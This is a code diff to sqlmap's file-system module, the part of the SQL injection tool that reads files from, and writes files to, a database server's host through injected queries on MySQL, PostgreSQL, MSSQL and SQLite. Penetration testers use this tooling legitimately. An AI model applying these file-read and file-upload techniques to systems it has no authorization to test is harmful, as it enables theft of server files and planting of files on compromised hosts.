@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -34,6 +34,7 @@ from lib.core.enums import CHARSET_TYPE
 from lib.core.enums import DBMS
 from lib.core.enums import EXPECTED
 from lib.core.enums import PAYLOAD
+from lib.core.exception import SqlmapNoneDataException
 from lib.core.exception import SqlmapUndefinedMethod
 from lib.core.settings import UNICODE_ENCODING
 from lib.request import inject
@@ -53,17 +54,22 @@ class Filesystem(object):
         if Backend.isDbms(DBMS.MYSQL):
             lengthQuery = "LENGTH(LOAD_FILE('%s'))" % remoteFile
 
+        elif Backend.isDbms(DBMS.PGSQL) and not fileRead and not (conf.direct or isStackingAvailable() or kb.get("gadget")):
+            lengthQuery = "LENGTH(LO_GET(%d))"
+
         elif Backend.isDbms(DBMS.PGSQL) and not fileRead:
-            lengthQuery = "SELECT SUM(LENGTH(data)) FROM pg_largeobject WHERE loid=%d" % self.oid
+            inject.goStacked("INSERT INTO %s(%s) SELECT lo_import('%s')" % (self.fileTblName, self.tblField, remoteFile), silent=True)
+
+            lengthQuery = "SELECT (SELECT COALESCE(SUM(LENGTH(data)),0) FROM pg_largeobject WHERE loid=CAST(%s.%s AS OID)) FROM %s" % (self.fileTblName, self.tblField, self.fileTblName)  # Note: there is no row if the file is missing
 
         elif Backend.isDbms(DBMS.SQLITE):
             lengthQuery = "LENGTH(readfile('%s'))" % remoteFile
 
         elif Backend.isDbms(DBMS.MSSQL):
             self.createSupportTbl(self.fileTblName, self.tblField, "VARBINARY(MAX)")
-            inject.goStacked("INSERT INTO %s(%s) SELECT %s FROM OPENROWSET(BULK '%s', SINGLE_BLOB) AS %s(%s)" % (self.fileTblName, self.tblField, self.tblField, remoteFile, self.fileTblName, self.tblField))
+            inject.goStacked(agent.runAsDBMSUser("INSERT INTO %s(%s) SELECT (SELECT %s FROM OPENROWSET(BULK '%s', SINGLE_BLOB) AS %s(%s))" % (self.getFullTblName(self.fileTblName), self.tblField, self.tblField, remoteFile, self.fileTblName, self.tblField)))
 
-            lengthQuery = "SELECT DATALENGTH(%s) FROM %s" % (self.tblField, self.fileTblName)
+            lengthQuery = "SELECT ISNULL(DATALENGTH(%s),0) FROM %s" % (self.tblField, self.fileTblName)  # Note: there is no row (instead of NULL) if the file is missing
 
         try:
             localFileSize = os.path.getsize(localFile)
@@ -74,16 +80,19 @@ class Filesystem(object):
 
         if fileRead and Backend.isDbms(DBMS.PGSQL):
             logger.info("length of read file '%s' cannot be checked on PostgreSQL" % remoteFile)
-            sameFile = True
+            sameFile = None
         elif lengthQuery is None:
             logger.info("length of the %s file '%s' cannot be checked on %s" % ("read" if fileRead else "written", remoteFile, Backend.getDbms()))
-            sameFile = True
+            sameFile = None if fileRead else True
         else:
             logger.debug("checking the length of the remote file '%s'" % remoteFile)
-            remoteFileSize = inject.getValue(lengthQuery, resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
+            if "LO_GET(" in lengthQuery:
+                remoteFileSize = self._loQuery(lengthQuery, remoteFile, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
+            else:
+                remoteFileSize = inject.getValue(lengthQuery, resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
             sameFile = None
 
-            if isNumPosStrValue(remoteFileSize):
+            if isNumPosStrValue(remoteFileSize) or localFileSize == 0 and getUnicode(remoteFileSize) == "0":
                 remoteFileSize = int(remoteFileSize)
                 localFile = getUnicode(localFile, encoding=sys.getfilesystemencoding() or UNICODE_ENCODING)
                 sameFile = False
@@ -94,15 +103,15 @@ class Filesystem(object):
                     infoMsg += "'%s' have the same size (%d B)" % (remoteFile, localFileSize)
                 elif remoteFileSize > localFileSize:
                     infoMsg = "the remote file '%s' is larger (%d B) than " % (remoteFile, remoteFileSize)
-                    infoMsg += "the local file '%s' (%dB)" % (localFile, localFileSize)
+                    infoMsg += "the local file '%s' (%d B)" % (localFile, localFileSize)
                 else:
                     infoMsg = "the remote file '%s' is smaller (%d B) than " % (remoteFile, remoteFileSize)
-                    infoMsg += "file '%s' (%d B)" % (localFile, localFileSize)
+                    infoMsg += "the local file '%s' (%d B)" % (localFile, localFileSize)
 
                 logger.info(infoMsg)
             else:
                 sameFile = False
-                warnMsg = "it looks like the file has not been written (usually "
+                warnMsg = "it looks like the file has not been written (this usually "
                 warnMsg += "occurs if the DBMS process user has no write "
                 warnMsg += "privileges in the destination path)"
                 logger.warning(warnMsg)
@@ -168,7 +177,7 @@ class Filesystem(object):
 
         if not retVal:
             if encoding == "hex":
-                content = "0x%s" % content
+                content = "0x%s" % content if content else "''"  # Note: a bare '0x' is not a valid literal
             elif encoding == "base64":
                 content = "'%s'" % content
 
@@ -203,27 +212,27 @@ class Filesystem(object):
 
     def nonStackedReadFile(self, remoteFile):
         errMsg = "'nonStackedReadFile' method must be defined "
-        errMsg += "into the specific DBMS plugin"
+        errMsg += "inside the specific DBMS plugin"
         raise SqlmapUndefinedMethod(errMsg)
 
     def stackedReadFile(self, remoteFile):
         errMsg = "'stackedReadFile' method must be defined "
-        errMsg += "into the specific DBMS plugin"
+        errMsg += "inside the specific DBMS plugin"
         raise SqlmapUndefinedMethod(errMsg)
 
     def unionWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
         errMsg = "'unionWriteFile' method must be defined "
-        errMsg += "into the specific DBMS plugin"
+        errMsg += "inside the specific DBMS plugin"
         raise SqlmapUndefinedMethod(errMsg)
 
     def nonStackedWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
         errMsg = "'nonStackedWriteFile' method must be defined "
-        errMsg += "into the specific DBMS plugin"
+        errMsg += "inside the specific DBMS plugin"
         raise SqlmapUndefinedMethod(errMsg)
 
     def stackedWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
         errMsg = "'stackedWriteFile' method must be defined "
-        errMsg += "into the specific DBMS plugin"
+        errMsg += "inside the specific DBMS plugin"
         raise SqlmapUndefinedMethod(errMsg)
 
     def readFile(self, remoteFile):
@@ -235,31 +244,34 @@ class Filesystem(object):
             fileContent = None
             kb.fileReadMode = True
 
-            if conf.direct or isStackingAvailable():
-                if isStackingAvailable():
-                    debugMsg = "going to try to read the file with stacked query SQL "
-                    debugMsg += "injection technique"
+            try:
+                if conf.direct or isStackingAvailable():
+                    if isStackingAvailable():
+                        debugMsg = "going to try to read the file with stacked query SQL "
+                        debugMsg += "injection technique"
+                        logger.debug(debugMsg)
+
+                    fileContent = self.stackedReadFile(remoteFile)
+                elif Backend.getIdentifiedDbms() in (DBMS.MYSQL, DBMS.PGSQL, DBMS.H2, DBMS.SQLITE, DBMS.HSQLDB):
+                    debugMsg = "going to try to read the file with non-stacked query "
+                    debugMsg += "SQL injection technique"
                     logger.debug(debugMsg)
 
-                fileContent = self.stackedReadFile(remoteFile)
-            elif Backend.isDbms(DBMS.MYSQL) or Backend.isDbms(DBMS.PGSQL) or Backend.isDbms(DBMS.H2) or Backend.isDbms(DBMS.SQLITE):
-                debugMsg = "going to try to read the file with non-stacked query "
-                debugMsg += "SQL injection technique"
-                logger.debug(debugMsg)
+                    fileContent = self.nonStackedReadFile(remoteFile)
+                else:
+                    errMsg = "none of the SQL injection techniques detected can "
+                    errMsg += "be used to read files from the underlying file "
+                    errMsg += "system of the back-end %s server" % Backend.getDbms()
+                    logger.error(errMsg)
 
-                fileContent = self.nonStackedReadFile(remoteFile)
-            else:
-                errMsg = "none of the SQL injection techniques detected can "
-                errMsg += "be used to read files from the underlying file "
-                errMsg += "system of the back-end %s server" % Backend.getDbms()
-                logger.error(errMsg)
-
-                fileContent = None
-
-            kb.fileReadMode = False
+                    fileContent = None
+            except SqlmapNoneDataException as ex:
+                if not kb.bruteMode:
+                    logger.warning(ex)
+            finally:
+                kb.fileReadMode = False
 
             if (isNoneValue(fileContent) or isNullValue(fileContent)) and not Backend.isDbms(DBMS.PGSQL):
-                self.cleanup(onlyFileTbl=True)
                 fileContent = None
             elif isListLike(fileContent):
                 newFileContent = ""
@@ -271,7 +283,7 @@ class Filesystem(object):
                         else:
                             chunk = ""
 
-                    if chunk:
+                    if chunk and (Backend.isDbms(DBMS.PGSQL) or not isNullValue(chunk)):
                         newFileContent += chunk
 
                 fileContent = newFileContent
@@ -279,23 +291,22 @@ class Filesystem(object):
             if fileContent is not None:
                 fileContent = decodeDbmsHexValue(fileContent, True)
 
-                if fileContent.strip():
-                    localFilePath = dataToOutFile(remoteFile, fileContent)
+            if fileContent:
+                localFilePath = dataToOutFile(remoteFile, fileContent)
+                sameFile = self.askCheckReadFile(localFilePath, remoteFile)
 
-                    if not Backend.isDbms(DBMS.PGSQL):
-                        self.cleanup(onlyFileTbl=True)
+                if sameFile is True:
+                    localFilePath += " (same file)"
+                elif sameFile is False:
+                    localFilePath += " (size differs from remote file)"
 
-                    sameFile = self.askCheckReadFile(localFilePath, remoteFile)
+                localFilePaths.append(localFilePath)
+            elif not kb.bruteMode:
+                errMsg = "no data retrieved"
+                logger.error(errMsg)
 
-                    if sameFile is True:
-                        localFilePath += " (same file)"
-                    elif sameFile is False:
-                        localFilePath += " (size differs from remote file)"
-
-                    localFilePaths.append(localFilePath)
-                elif not kb.bruteMode:
-                    errMsg = "no data retrieved"
-                    logger.error(errMsg)
+            if not Backend.isDbms(DBMS.PGSQL):  # Note: has to be done after the length check (as it can use the support table too)
+                self.cleanup(onlyFileTbl=True)
 
         return localFilePaths
 
@@ -306,39 +317,39 @@ class Filesystem(object):
 
         self.checkDbmsOs()
 
-        if localFile.endswith('_'):
+        if localFile.endswith('_') and localFile != conf.fileWrite:  # Note: own (cloaked) files only
             localFile = getUnicode(decloakToTemp(localFile))
 
         if conf.direct or isStackingAvailable():
             if isStackingAvailable():
-                debugMsg = "going to upload the file '%s' with " % fileType
+                debugMsg = "going to upload the file '%s' with " % localFile
                 debugMsg += "stacked query technique"
                 logger.debug(debugMsg)
 
             written = self.stackedWriteFile(localFile, remoteFile, fileType, forceCheck)
             self.cleanup(onlyFileTbl=True)
         elif Backend.isDbms(DBMS.PGSQL) and inject.getGadget():
-            debugMsg = "going to upload the file '%s' with " % fileType
+            debugMsg = "going to upload the file '%s' with " % localFile
             debugMsg += "large object technique through a gadget"
             logger.debug(debugMsg)
 
             written = self.stackedWriteFile(localFile, remoteFile, fileType, forceCheck)
             self.cleanup(onlyFileTbl=True)
         elif isTechniqueAvailable(PAYLOAD.TECHNIQUE.UNION) and Backend.isDbms(DBMS.MYSQL):
-            debugMsg = "going to upload the file '%s' with " % fileType
+            debugMsg = "going to upload the file '%s' with " % localFile
             debugMsg += "UNION query technique"
             logger.debug(debugMsg)
 
             written = self.unionWriteFile(localFile, remoteFile, fileType, forceCheck)
         elif Backend.isDbms(DBMS.MYSQL):
-            debugMsg = "going to upload the file '%s' with " % fileType
+            debugMsg = "going to upload the file '%s' with " % localFile
             debugMsg += "LINES TERMINATED BY technique"
             logger.debug(debugMsg)
 
             written = self.linesTerminatedWriteFile(localFile, remoteFile, fileType, forceCheck)
-        elif Backend.isDbms(DBMS.SQLITE):
-            debugMsg = "going to upload the file '%s' with " % fileType
-            debugMsg += "'writefile' function"
+        elif Backend.isDbms(DBMS.SQLITE) or Backend.isDbms(DBMS.PGSQL):
+            debugMsg = "going to upload the file '%s' with " % localFile
+            debugMsg += "%s function" % ("'writefile'" if Backend.isDbms(DBMS.SQLITE) else "large object")
             logger.debug(debugMsg)
 
             written = self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
